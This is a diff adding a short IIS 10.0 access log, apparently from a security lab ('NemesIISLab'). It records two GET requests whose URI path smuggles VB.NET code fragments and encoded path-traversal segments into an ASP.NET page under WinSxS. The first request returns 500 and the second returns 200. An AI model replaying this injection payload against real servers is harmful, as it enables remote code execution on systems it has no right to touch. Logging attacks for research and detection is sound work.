@@ -1,0 +1,6 @@
+#Software: Microsoft Internet Information Services 10.0
+#Version: 1.0
+#Date: 2026-12-10 13:45:07
+#Fields: date time s-sitename s-computername s-ip cs-method cs-uri-stem cs-uri-query s-port cs-username c-ip cs-version cs(User-Agent) cs(Cookie) cs(Referer) cs-host sc-status sc-substatus sc-win32-status sc-bytes cs-bytes time-taken X-Forwarded-For Content-Type https
+2026-12-10 13:45:07 W3SVC1 nemesiis 192.0.2.10 GET /:%E2%80%9C,1)%E2%80%A8%23If%20P=0%20End%20Sub%20Shared%20Sub%20New%20%27cbd77eae/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/%2e%2e/%2e%2e run=1 8000 - 198.51.100.10 HTTP/1.1 NemesIISLab/1.0 - - - 500 0 0 - - 695 - text/html off
+2026-12-10 13:45:08 W3SVC1 nemesiis 192.0.2.10 GET /:%E2%80%9C,1)%E2%80%A8%23If%20P=0%20End%20Sub%20Shared%20Sub%20New%20%27f9aed6f2/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/%2e%2e/%2e%2e run=1 8000 - 198.51.100.10 HTTP/1.1 NemesIISLab/1.0 - - - 200 0 0 - - 285 - text/html off
